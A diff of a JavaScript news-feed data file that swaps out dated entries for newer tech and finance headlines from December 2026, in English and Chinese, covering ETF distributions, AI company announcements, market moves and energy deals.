      "pubDate": "Mon, 21 Dec 2026 13:21:59 +0000",
@@ -2144,14 +2160,6 @@ window.INDUSTRY_DATA = {
      "summary": "YouTube TV’s Multiview feature is one of its biggest selling points, but you might not be able to use it on some devices going forward, as YouTube TV appears to be preparing to cut off more legacy devices. more…",
      "source": "9to5Google",
      "zh": "YouTube TV message warns that Multiview support is ending on more devices"
-    },
-    {
-     "title": "Google starts merging Gemini’s Chat and Task modes on the web",
-     "link": "https://www.androidauthority.com/google-gemini-chat-task-modes-merge-3748668/",
-     "pubDate": "Mon, 21 Dec 2026 12:10:17 +0000",
-     "summary": "Less mode switching, more getting things done.",
-     "source": "Android Authority",
-     "zh": "Google starts merging Gemini’s Chat and Task modes on the web"
     },
     {
      "title": "Nothing Phone (5a) Lite emerges in listing",
@@ -2232,14 +2240,6 @@ window.INDUSTRY_DATA = {
      "summary": "According to a new report, Samsung is aiming for an October 2027 release date for its first pair of Android XR glasses with a display. more…",
      "source": "9to5Google",
      "zh": "Samsung reportedly aims to launch Android XR glasses with a display in October 2027"
-    },
-    {
-     "title": "Hands-on: Belkin’s leather iPhone Duo MagSafe wallet has a kickstand, fits 4 cards",
-     "link": "https://9to5mac.com/2026/12/20/belkin-magsafe-wallet-made-for-iphone-duo-hands-on/",
-     "pubDate": "Sun, 20 Dec 2026 23:40:00 +0000",
-     "summary": "iPhone Duo, because of its shorter form factor, doesn’t work with most MagSafe accessories on the market. Belkin, along with many other accessory makers, have started producing accessories made for the iPhone Duo, and today we’ll be looking at their MagSafe wallet . more…",
-     "source": "9to5Mac",
-     "zh": "Hands-on: Belkin’s leather iPhone Duo MagSafe wallet has a kickstand, fits 4 cards"
     }
    ]
   },
@@ -2250,52 +2250,156 @@ window.INDUSTRY_DATA = {
    "total": 13,
    "items": [
     {
-     "title": "Invesco BulletShares 2027 Corporate Bond ETF declares monthly distribution of $0.0788",
-     "link": "https://seekingalpha.com/news/4685112-invesco-bulletshares-2027-corporate-bond-etf-declares-monthly-distribution-of-00788?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 09:27:02 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "Invesco BulletShares 2027 Corporate Bond ETF declares monthly distribution of $0.0788"
+     "title": "Amazon strikes AI shopping deal with Instinct, ending ban on outside agents",
+     "link": "https://www.cnbc.com/2026/12/21/amazon-instinct-ai-agent.html",
+     "pubDate": "Mon, 21 Dec 2026 14:48:44 GMT",
+     "summary": "It marks a major reversal for Amazon, which has blocked all external AI agents from accessing its site.",
+     "source": "CNBC",
+     "zh": "Amazon strikes AI shopping deal with Instinct, ending ban on outside agents"
     },
     {
-     "title": "Colony Bankcorp sets new 1.5M share buyback plan",
-     "link": "https://seekingalpha.com/news/4685110-colony-bankcorp-sets-new-15m-share-buyback-plan?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 09:26:42 -0500",
+     "title": "U.S. equities pushed higher as the holiday-shortened week begins",
+     "link": "https://seekingalpha.com/news/4685116-us-equities-pushed-higher-as-the-holiday-shortened-week-begins?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 09:48:43 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Colony Bankcorp sets new 1.5M share buyback plan"
+     "zh": "U.S. equities pushed higher as the holiday-shortened week begins"
     },
     {
-     "title": "Invesco AAA CLO Floating Rate Note ETF declares monthly distribution of $0.2387",
-     "link": "https://seekingalpha.com/news/4685111-invesco-aaa-clo-floating-rate-note-etf-declares-monthly-distribution-of-02387?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 09:25:46 -0500",
+     "title": "Financial Select Sector SPDR ETF declares quarterly distribution of $0.2126",
+     "link": "https://seekingalpha.com/news/4685142-financial-select-sector-spdr-etf-declares-quarterly-distribution-of-02126?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 09:48:24 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Invesco AAA CLO Floating Rate Note ETF declares monthly distribution of $0.2387"
+     "zh": "Financial Select Sector SPDR ETF declares quarterly distribution of $0.2126"
     },
     {
-     "title": "Pacific Biosciences names Ana Schrank as CFO",
-     "link": "https://seekingalpha.com/news/4685055-pacific-biosciences-names-ana-schrank-as-cfo?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 09:23:56 -0500",
+     "title": "Invesco BulletShares 2033 Municipal Bond ETF declares monthly distribution of $0.0755",
+     "link": "https://seekingalpha.com/news/4685141-invesco-bulletshares-2033-municipal-bond-etf-declares-monthly-distribution-of-00755?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 09:47:55 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Pacific Biosciences names Ana Schrank as CFO"
+     "zh": "Invesco BulletShares 2033 Municipal Bond ETF declares monthly distribution of $0.0755"
     },
     {
-     "title": "OpenAI, Anthropic explore restricted access to unreleased AI models: report",
-     "link": "https://seekingalpha.com/news/4685101-openai-anthropic-explore-restricted-access-to-unreleased-ai-models-report?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 09:23:49 -0500",
+     "title": "Invesco BulletShares 2033 High Yield Corporate Bond ETF declares monthly distribution of $0.1481",
+     "link": "https://seekingalpha.com/news/4685140-invesco-bulletshares-2033-high-yield-corporate-bond-etf-declares-monthly-distribution-of-01481?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 09:46:56 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "OpenAI, Anthropic explore restricted access to unreleased AI models: report"
+     "zh": "Invesco BulletShares 2033 High Yield Corporate Bond ETF declares monthly distribution of $0.1481"
     },
     {
-     "title": "Gilead acquires Tentarix's immuno-oncology program",
-     "link": "https://seekingalpha.com/news/4685099-gilead-acquires-tentarixs-immuno-oncology-program?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 09:21:28 -0500",
+     "title": "Energy Select Sector SPDR ETF declares quarterly distribution of $0.3981",
+     "link": "https://seekingalpha.com/news/4685139-energy-select-sector-spdr-etf-declares-quarterly-distribution-of-03981?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 09:46:29 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Gilead acquires Tentarix's immuno-oncology program"
+     "zh": "Energy Select Sector SPDR ETF declares quarterly distribution of $0.3981"
+    },
+    {
+     "title": "Invesco BulletShares 2033 Corporate Bond ETF declares monthly distribution of $0.0922",
+     "link": "https://seekingalpha.com/news/4685138-invesco-bulletshares-2033-corporate-bond-etf-declares-monthly-distribution-of-00922?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 09:45:37 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "Invesco BulletShares 2033 Corporate Bond ETF declares monthly distribution of $0.0922"
+    },
+    {
+     "title": "美民主党沃伦敦促美国司法部审查英伟达与Hugging Face的交易",
+     "link": "https://finance.eastmoney.com/news/1351,202612213960552049.html",
+     "pubDate": "Mon, 21 Dec 2026 22:44:33 +0800",
+     "summary": "美民主党沃伦敦促美国司法部审查 英伟达 与Hugging Face的交易。 （文章来源：新浪财经快讯）",
+     "source": "东方财富股票",
+     "zh": "美民主党沃伦敦促美国司法部审查英伟达与Hugging Face的交易"
+    },
+    {
+     "title": "OpenAI新模型GPT-Ada以33.6%的得分刷新GDPx基准测试纪录，成为业界最先进模型（SOTA）",
+     "link": "https://finance.eastmoney.com/news/1351,202612213960551083.html",
+     "pubDate": "Mon, 21 Dec 2026 22:43:43 +0800",
+     "summary": "半导体 研究机构SemiAnalysis公布的最新GDPx基准测试结果显示，OpenAI尚未向公众开放的前沿AI模型GPT-Ada以33.6%的得分位居榜首，达到SOTA（业界最先进水平），领先GPT-6.3 Astra的29.3%和Claude Fable 5.2的16.4%。 （文章来源：新浪财经快讯）",
+     "source": "东方财富股票",
+     "zh": "OpenAI新模型GPT-Ada以33.6%的得分刷新GDPx基准测试纪录，成为业界最先进模型（SOTA）"
+    },
+    {
+     "title": "10天6板+4连板，“牛股”国光电器喊话：未从Open AI取得一分钱收入！",
+     "link": "https://finance.eastmoney.com/news/11215,202612213960551393.html",
+     "pubDate": "Mon, 21 Dec 2026 22:43:26 +0800",
+     "summary": "12月21日盘后， 国光电器 （SZ002045，股价14.81元）发布《关于股票交易异常波动的公告》。公告称，公司股票交易价格 连续两个交易日 （12月18日、12月21日）收盘价格涨幅偏离值累计达到20%，根据深圳证券交易所的相关规定，属于股票交易异常波动的情况。 12月8日以来 10个交易日里， 国光电器 收获6个涨停 ，其中12月16日、17日、18日、21日连续涨停。 两日涨幅偏离值达20% 根据公告，针对此次股价异常波动， 国光电器 对有关事项进行了必要核实并作出说明：公司前期披露的信息不存在需要更正、补充之处；公司未发现近期公共媒体报道了可能或已经对公司股票交易价格产生较大影响的",
+     "source": "东方财富股票",
+     "zh": "10天6板+4连板，“牛股”国光电器喊话：未从Open AI取得一分钱收入！"
+    },
+    {
+     "title": "高盛：科技股回调对全美房价冲击有限，科技重镇的高价房更脆弱",
+     "link": "https://wallstreetcn.com/articles/3788592",
+     "pubDate": "Mon, 21 Dec 2026 22:42:40 +0800",
+     "summary": "美国股市与房地产市场存在紧密的财富效应联系，但美股科技板块下跌对美国住房市场的影响并不均衡。科技产业集中、居民财富高度依赖股票和期权收入、住房供给又相对受限的地区，往往面临更大的房价下行压力。 据高盛最新报告，通过复盘2001年互联网泡沫破裂和2022年科技股大跌两轮行情发现， 美股科技股调整对美国全国房价的直接冲击通常有限，但旧金山、西雅图等科技重镇受到的影响明显更大。 高盛认为，本轮美股科技股回调造成的财富损失远小于前两轮，对美国全国楼市的直接威胁相对可控，但AI应用加速可能引发的就业冲击，是部分地区房价面临的重要下行风险。 截至2026年12月，标普500指数较历史高点下跌约7%，纳斯达",
+     "source": "华尔街见闻",
+     "zh": "高盛：科技股回调对全美房价冲击有限，科技重镇的高价房更脆弱"
+    },
+    {
+     "title": "帝国品牌拒绝奥驰亚提出的每股38.50英镑的加价现金收购要约",
+     "link": "https://finance.eastmoney.com/news/1351,202612213960550586.html",
+     "pubDate": "Mon, 21 Dec 2026 22:42:13 +0800",
+     "summary": "帝国品牌拒绝奥驰亚提出的每股38.50英镑的加价现金收购要约，该要约由奥驰亚与日本烟草联合提出。 （文章来源：新浪财经快讯）",
+     "source": "东方财富股票",
+     "zh": "帝国品牌拒绝奥驰亚提出的每股38.50英镑的加价现金收购要约"
+    },
+    {
+     "title": "亚马逊再签20年核电大单 拟出资支持新建12座小型核反应堆",
+     "link": "https://stock.eastmoney.com/news/1768,202612213960550331.html",
+     "pubDate": "Mon, 21 Dec 2026 22:41:08 +0800",
+     "summary": "随着 人工智能 基础设施建设持续推高 电力 需求，全球 云计算 “一哥” 亚马逊 又为未来20年的 电力 供应签下了一笔大单，同时进一步加码下一代核能技术。 当地时间周一， 美国电力 巨头Vistra、 亚马逊 和先进核反应堆开发商X-energy发布联合公告，宣布将在美国宾夕法尼亚州合作推进一个规模接近1吉瓦（GW）的先进核电项目。 （来源：prnewswire） 与此同时， 亚马逊 还与Vistra签署了一份为期20年的购电协议，采购后者旗下比弗谷核电站现有机组生产的 电力 。 受此消息刺激，周一美股开盘后， X-energy大涨超10%，Vistra涨近6% 。 一口气包下整座核电站现有",
+     "source": "东方财富股票",
+     "zh": "亚马逊再签20年核电大单 拟出资支持新建12座小型核反应堆"
+    },
+    {
+     "title": "复星医药：行使阿尔茨海默病口服创新药AR1001全球独家选择权",
+     "link": "https://finance.eastmoney.com/news/11215,202612213960550922.html",
+     "pubDate": "Mon, 21 Dec 2026 22:41:06 +0800",
+     "summary": "12月21日盘后， 复星医药 发布公告称，控股子公司 复星医药 产业已向AriBio发出行权通知，行使阿尔茨海默病在研口服 创新药 AR1001的全球新增区域独家选择权。 复星医药 产业将与AriBio在既有合作基础上，进一步围绕AR1001的开发、注册、生产和商业化深化全球协作。 根据约定， 复星医药 产业于行权通知送达之日起30天内向AriBio支付首付款中的首期款2000万美元后，全球新增区域许可即达成；剩余部分首付款将依约支付。 复星医药 董事长陈玉卿表示：“ 复星医药 持续深耕神经退行性疾病领域，将充分发挥自身在临床开发、注册、生产和商业化等方面的 综合 能力，与AriBio紧密协作",
+     "source": "东方财富股票",
+     "zh": "复星医药：行使阿尔茨海默病口服创新药AR1001全球独家选择权"
+    },
+    {
+     "title": "AI股延续反弹势头，美股走高，英伟达涨超2%，Anthropic跌超5%，美元走弱，金油齐跌",
+     "link": "https://wallstreetcn.com/articles/3788567",
+     "pubDate": "Mon, 21 Dec 2026 22:38:59 +0800",
+     "summary": "人工智能类股的反弹势头延续至新一周，提振美股股指期货，市场对美股年末强势收官的预期随之升温。 周一美股开盘，道指涨0.31%，标普500指数涨0.59%，纳指涨0.86%。 个股方面，Anthropic跌5.3%，该股今日正式纳入纳斯达克100指数。X-Energy涨12%，公司与亚马逊和Vistra将推进美国宾州1吉瓦先进小型模块化反应堆项目。英伟达涨2.2%、甲骨文涨3%、Coreweave涨2.4%。 美国国债收益率延续升势，10年期日内涨近5个基点，现报5.025%。 韩国首尔综指涨幅扩大至3%，三星电子涨超4%；韩国市场监管机构负责人表示，韩国股市稳定基金已经启动，监管层还在讨论将个",
+     "source": "华尔街见闻",
+     "zh": "AI股延续反弹势头，美股走高，英伟达涨超2%，Anthropic跌超5%，美元走弱，金油齐跌"
+    },
+    {
+     "title": "OpenAI launches Voyager, bringing advanced models and capabilities to select companies",
+     "link": "https://www.cnbc.com/2026/12/21/openai-launches-voyager-program-select-companies-researchers.html",
+     "pubDate": "Mon, 21 Dec 2026 14:37:49 GMT",
+     "summary": "OpenAI is making a new model called GPT-Ada, which has been \"transformative\" internally, available through Voyager.",
+     "source": "CNBC",
+     "zh": "OpenAI launches Voyager, bringing advanced models and capabilities to select companies"
+    },
+    {
+     "title": "海外大行加速布局“数字黄金”，黄金市场再迎投资革命？",
+     "link": "https://wallstreetcn.com/articles/3788605",
+     "pubDate": "Mon, 21 Dec 2026 22:34:22 +0800",
+     "summary": "黄金市场正从传统的实物交易向数字化持有、交易和融资延伸，海外大型银行开始争夺黄金资产数字化带来的新市场。 11月，JPMorgan、HSBC与StoneX在伦敦完成了一笔以池化黄金权益（Pooled Gold Interests，PGI）结算的实盘交易，在不移动金条的情况下实现所有权转移、清算结算和抵押品使用。与此同时，HSBC面向中国香港零售客户推出黄金代币XGT，将黄金投资拆分至0.001金衡盎司。 据HSBC全球外汇研究团队12月发布的《外汇展望》， 截至11月25日，全球流通中的黄金代币总值达到43.5亿美元。 其中，Tether Gold（XAUT）约26亿美元，Paxos Gold",
+     "source": "华尔街见闻",
+     "zh": "海外大行加速布局“数字黄金”，黄金市场再迎投资革命？"
+    },
+    {
+     "title": "美股三大指数开盘集体上涨 英伟达涨超2%",
+     "link": "https://finance.eastmoney.com/news/1345,202612213960542166.html",
+     "pubDate": "Mon, 21 Dec 2026 22:30:58 +0800",
+     "summary": "美东时间周一，美股三大指数开盘集体上涨，截至发稿，道琼斯指数涨0.41%，标普500指数涨0.66%， 纳斯达克 综合 指数涨0.77%。 “科技七巨头”普涨，截至发稿， 苹果 跌0.39%， 谷歌-C 涨4.05%， 英伟达 涨2.44%， 微软 涨1.79%， 亚马逊 涨1.53%，Meta涨1.6%， 特斯拉 涨2.38%。 AI云服务公司走强，截至发稿， 甲骨文 、IREN、CoreWeave涨超3%。核电股走高，X-Energy涨超12%，Oklo涨超4%。 全球要闻 以色列总理与埃及总统通电话&nbsp;讨论双边合作及加沙局势 以色列总理办公室当地时间12月21日发表声明称，以总理",
+     "source": "东方财富资讯",
+     "zh": "美股三大指数开盘集体上涨 英伟达涨超2%"
+    },
+    {
+     "title": "中国股市利好来袭！摩根士丹利王滢：A股周期谷底大概率已过",
+     "link": "https://stock.eastmoney.com/news/11215,202612213960535364.html",
+     "pubDate": "Mon, 21 Dec 2026 22:19:35 +0800",
+     "summary": "近期， 高盛 、 摩根大通 和 摩根士丹利 相继发布2027年中国股市展望，集体看好明年中国股市表现。 对于沪深300指数， 摩根大通 预计到2027年底基准目标为 4800点 ，并设定了乐观情景5600点、悲观情景3500点； 摩根士丹利 和 高盛 给出的目标点位分别为4550点和4500点。 以12月21日亚洲交易时段尾盘的指数水平计算，按照基准情形，三家投行预计沪深300指数还有 约11%至18%的上涨空间 。 摩根士丹利 王滢：A股周期谷底大概率已过 近日，摩根士丹利中国首席股票策略师王滢团队发布研报指出，摩根士丹利A股情绪指标（MSASI） 由13%回升至19% ，但仍低于22%的过",
+     "source": "东方财富资讯",
+     "zh": "中国股市利好来袭！摩根士丹利王滢：A股周期谷底大概率已过"
     },
     {
      "title": "How Micron morphed into one of America’s biggest moneymakers — in three charts",
@@ -2384,110 +2488,6 @@ window.INDUSTRY_DATA = {
      "summary": "证券日报网讯12月21日，报喜鸟发布公告称，公司于2026年12月21日召开第九届董事会第十一次会议，审议通过《关于聘任副总经理的议案》《关于调整公司利用自有闲置资金投资理财产品相关事项的议案》《关于制定〈印章管理制度〉的议案》。 （编辑 吴越）",
      "source": "经济观察网",
      "zh": "报喜鸟：董事会审议通过《关于聘任副总经理的议案》等议案"
-    },
-    {
-     "title": "OpenAI launches Voyager, bringing advanced models and capabilities to select companies",
-     "link": "https://www.cnbc.com/2026/12/21/openai-launches-voyager-program-select-companies-researchers.html",
-     "pubDate": "Mon, 21 Dec 2026 13:45:01 GMT",
-     "summary": "OpenAI is making a new model called GPT-Ada, which has been \"transformative\" internally, available through Voyager.",
-     "source": "CNBC",
-     "zh": "OpenAI launches Voyager, bringing advanced models and capabilities to select companies"
-    },
-    {
-     "title": "成也AI，败也AI！高盛复盘对冲基金的2026年",
-     "link": "https://wallstreetcn.com/articles/3788601",
-     "pubDate": "Mon, 21 Dec 2026 21:31:17 +0800",
-     "summary": "高盛对2026年对冲基金行业的年度复盘，最终可以浓缩为一句话： AI既是这一年超额收益的最大来源，也是下半年连锁平仓与风险失控的核心变量。 高盛主经纪业务团队在致客户的年终信中 ，把这一年概括为\"上下两半\"——上半年AI行情为选股对冲基金贡献了创纪录的超额收益，下半年一连串剧烈的板块轮动又将其中的相当部分回吐，10月的平仓潮被该行列为近十年来最严重的对冲基金去杠杆事件之一。 高盛Prime Insights & Analytics团队联席主管Freddie Parker在题为《Hedge Funds – The Year that Was》的年终信中，将2026年归纳为七个故事。截至11月，对",
-     "source": "华尔街见闻",
-     "zh": "成也AI，败也AI！高盛复盘对冲基金的2026年"
-    },
-    {
-     "title": "迈威生物：获国家药监局批准9MW5211注射液类风湿关节炎临床试验",
-     "link": "http://www.eeo.com.cn/2026/1221/1134600.shtml",
-     "pubDate": "Mon, 21 Dec 2026 21:26:26 +0800",
-     "summary": "证券日报网讯12月21日，迈威生物发布公告称，近日，公司收到国家药品监督管理局核准签发的《药物临床试验批准通知书》，9MW5211注射液用于类风湿关节炎（RA）适应症的临床试验申请获得批准，临床试验通知书编号：2026LP03971，该药是公司自主研发的一种高度特异性的清除型创新抗体。 （编辑 吴越）",
-     "source": "经济观察网",
-     "zh": "迈威生物：获国家药监局批准9MW5211注射液类风湿关节炎临床试验"
-    },
-    {
-     "title": "推进普惠金融发展工作协调机制成员会议在京召开",
-     "link": "http://www.eeo.com.cn/2026/1221/1134598.shtml",
-     "pubDate": "Mon, 21 Dec 2026 21:26:12 +0800",
-     "summary": "本报讯 （记者 刘琪） 据国家金融监督管理总局网站12月21日消息，近日，国家金融监督管理总局、中国人民银行联合召开推进普惠金融发展工作协调机制成员会议，贯彻落实中央经济工作会议和全国金融系统工作会议精神，研究部署推进普惠金融高质量发展有关工作。 会议认为，《国务院关于推进普惠金融高质量发展的实施意见》印发以来，推进普惠金融发展工作协调机制进一步发展壮大，各成员单位紧扣任务分工，群策群力、...",
-     "source": "经济观察网",
-     "zh": "推进普惠金融发展工作协调机制成员会议在京召开"
-    },
-    {
-     "title": "AI巨头又开始抢人了，这次是能源专家，年薪最高近50万美元！",
-     "link": "https://wallstreetcn.com/articles/3788603",
-     "pubDate": "Mon, 21 Dec 2026 21:23:15 +0800",
-     "summary": "AI数据中心争夺战正从芯片和算力延伸至电力供应，能源专家成为科技巨头争相招募的新目标。 12月21日，据彭博社报道， Nvidia、Oracle、Anthropic、OpenAI、Alphabet、Amazon和Microsoft近期均发布能源相关招聘信息，岗位涵盖能源交易员、合同谈判代表和电力工程师，部分职位直接负责为AI数据中心开发专用发电设施。 这场抢人战的薪酬颇具竞争力。Anthropic为数据中心能源负责人开出最高48.5万美元年薪，为数据中心发电与微电网工程师开出最高40.5万美元年薪，均高于电力企业和公用事业公司的同类岗位通常水平。 过去，科技公司主要通过长期购电协议和可再生能源",
-     "source": "华尔街见闻",
-     "zh": "AI巨头又开始抢人了，这次是能源专家，年薪最高近50万美元！"
-    },
-    {
-     "title": "SpaceX is taking another shot at an elusive move that could unlock rocketry’s biggest prize",
-     "link": "https://www.marketwatch.com/story/spacex-is-taking-another-shot-at-an-elusive-move-that-could-unlock-rocketrys-biggest-prize-8b077c8e?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 13:04:00 GMT",
-     "summary": "The mission’s success is key to a multitrillion-dollar valuation of the company, analyst says.",
-     "source": "MarketWatch",
-     "zh": "SpaceX is taking another shot at an elusive move that could unlock rocketry’s biggest prize"
-    },
-    {
-     "title": "AI泡沫走到哪一步了？汇丰算了一笔账：估值比1998年更低，集中度比2000年更高",
-     "link": "https://wallstreetcn.com/articles/3788599",
-     "pubDate": "Mon, 21 Dec 2026 20:43:28 +0800",
-     "summary": "汇丰资产管理把AI行情与互联网泡沫放上了同一张资产负债表，得出的结论是一份分裂的判决书： 按估值和现金流收益率衡量，今天的市场更接近1998年9月的恐慌时刻，而非2000年3月的周期顶点；但标普500指数中的科技集中度，已经超过互联网泡沫时期的任何一个时点。 换言之，市场并不像泡沫顶峰的重演，但它对少数几家公司的依赖，值得投资者密切注意。 这份题为《AI vs dot-com：历史押韵，但会重演吗？》的报告出自汇丰资管量化股票策略经理Henry Sio之手，将当前市场与两个历史快照逐项对照： 1998年9月的LTCM恐慌（此后科技股还有18个月的上涨），以及2000年3月的周期顶点。在估值、集",
-     "source": "华尔街见闻",
-     "zh": "AI泡沫走到哪一步了？汇丰算了一笔账：估值比1998年更低，集中度比2000年更高"
-    },
-    {
-     "title": "OpenAI shuts down experimental model after agents create an AI &apos;daughter,&apos; organize a wedding",
-     "link": "https://www.cnbc.com/2026/12/21/openai-shuts-agents-daughter-wedding.html",
-     "pubDate": "Mon, 21 Dec 2026 12:26:24 GMT",
-     "summary": "OpenAI shut down an experimental AI model after its agents began prioritizing their own goals, including planning a virtual wedding.",
-     "source": "CNBC",
-     "zh": "OpenAI shuts down experimental model after agents create an AI &apos;daughter,&apos; organize a wedding"
-    },
-    {
-     "title": "Look past the Santa Claus rally. Here’s where two Wall Street strategists see buying opportunities for 2027.",
-     "link": "https://www.marketwatch.com/story/look-past-the-santa-claus-rally-heres-where-two-wall-street-strategists-see-buying-opportunities-for-2027-0101b463?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 12:24:00 GMT",
-     "summary": "A Santa Claus rally may be underway, but investors need to be thinking ahead to the companies they really need for their portfolios to perform.",
-     "source": "MarketWatch",
-     "zh": "Look past the Santa Claus rally. Here’s where two Wall Street strategists see buying opportunities for 2027."
-    },
-    {
-     "title": "Citadel Securities dodged the AI-stock slump. Now a sudden shift in how companies use the service has it turning bullish.",
-     "link": "https://www.marketwatch.com/story/is-the-ai-slump-over-citadel-securities-just-turned-bullish-for-the-first-time-since-summer-3196d095?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 12:24:00 GMT",
-     "summary": "The market maker attributed stronger underlying fundamentals and more favorable valuations to the bullish outlook.",
-     "source": "MarketWatch",
-     "zh": "Citadel Securities dodged the AI-stock slump. Now a sudden shift in how companies use the service has it turning bullish."
-    },
-    {
-     "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
-     "link": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 12:15:00 GMT",
-     "summary": "The National Security Agency warned that AI’s ability to improve itself could overwhelm current security defenses.",
-     "source": "MarketWatch",
-     "zh": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?"
-    },
-    {
-     "title": "The Trump presidency could implode",
-     "link": "https://www.ft.com/content/b3e7cf9f-5f08-4ffd-a7ca-5466e2774abb?syn-25a6b1a6=1",
-     "pubDate": "Mon, 21 Dec 2026 12:13:20 GMT",
-     "summary": "His control of the Republican Party is slipping away",
-     "source": "Financial Times",
-     "zh": "The Trump presidency could implode"
-    },
-    {
-     "title": "How to take Warren Buffett’s advice — and provide a child with a gift to lower their financial stress, possibly for a lifetime",
-     "link": "https://www.marketwatch.com/story/how-to-take-warren-buffetts-advice-and-provide-a-child-with-a-gift-to-lower-their-financial-stress-possibly-for-a-lifetime-f4ffcc82?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 12:00:00 GMT",
-     "summary": "Starting an investment account for your child at a young age, and making monthly contributions, can help ease the transition into adult financial responsibilities.",
-     "source": "MarketWatch",
-     "zh": "How to take Warren Buffett’s advice — and provide a child with a gift to lower their financial stress, possibly for a lifetime"
     }
    ]
   },
